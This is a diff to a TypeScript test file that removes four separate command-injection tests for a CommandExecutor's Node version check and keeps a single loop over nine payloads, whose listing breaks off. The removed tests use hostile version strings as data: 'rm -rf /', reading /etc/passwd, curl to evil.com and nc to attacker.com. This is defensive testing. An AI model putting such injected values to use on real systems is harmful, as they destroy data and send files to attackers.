@@ -50,58 +50,7 @@ describe('CommandExecutor - Security: Node Version Validation Integration', () =
     // =================================================================
 
     describe('security: command injection prevention', () => {
-        it('should block semicolon injection BEFORE execa() is called', async () => {
-            // Given: Malicious nodeVersion with semicolon injection
-            const maliciousVersion = '20; rm -rf /';
-            const options: ExecuteOptions = { useNodeVersion: maliciousVersion };
-
-            // When: Attempting to execute command
-            const promise = commandExecutor.execute('npm install', options);
-
-            // Then: Validation throws error BEFORE execa() is called
-            await expect(promise).rejects.toThrow(/invalid Node.js version format/i);
-            expect(mockExeca).not.toHaveBeenCalled();
-        });
-
-        it('should block ampersand AND injection BEFORE execa() is called', async () => {
-            // Given: Malicious nodeVersion with && injection
-            const maliciousVersion = '20 && cat /etc/passwd';
-            const options: ExecuteOptions = { useNodeVersion: maliciousVersion };
-
-            // When: Attempting to execute command
-            const promise = commandExecutor.execute('npm install', options);
-
-            // Then: Validation throws error BEFORE execa() is called
-            await expect(promise).rejects.toThrow(/invalid Node.js version format/i);
-            expect(mockExeca).not.toHaveBeenCalled();
-        });
-
-        it('should block ampersand background injection BEFORE execa() is called', async () => {
-            // Given: Malicious nodeVersion with & background execution
-            const maliciousVersion = '20 & curl evil.com';
-            const options: ExecuteOptions = { useNodeVersion: maliciousVersion };
-
-            // When: Attempting to execute command
-            const promise = commandExecutor.execute('npm install', options);
-
-            // Then: Validation throws error BEFORE execa() is called
-            await expect(promise).rejects.toThrow(/invalid Node.js version format/i);
-            expect(mockExeca).not.toHaveBeenCalled();
-        });
-
-        it('should block pipe injection BEFORE execa() is called', async () => {
-            // Given: Malicious nodeVersion with pipe injection
-            const maliciousVersion = '20 | nc attacker.com 1234';
-            const options: ExecuteOptions = { useNodeVersion: maliciousVersion };
-
-            // When: Attempting to execute command
-            const promise = commandExecutor.execute('npm install', options);
-
-            // Then: Validation throws error BEFORE execa() is called
-            await expect(promise).rejects.toThrow(/invalid Node.js version format/i);
-            expect(mockExeca).not.toHaveBeenCalled();
-        });
-
+        // Every payload is checked in this one loop.
         it('should block ALL 9 injection payloads comprehensively', async () => {
             // Given: Comprehensive injection payload array from security test suite
             const injectionPayloads = [
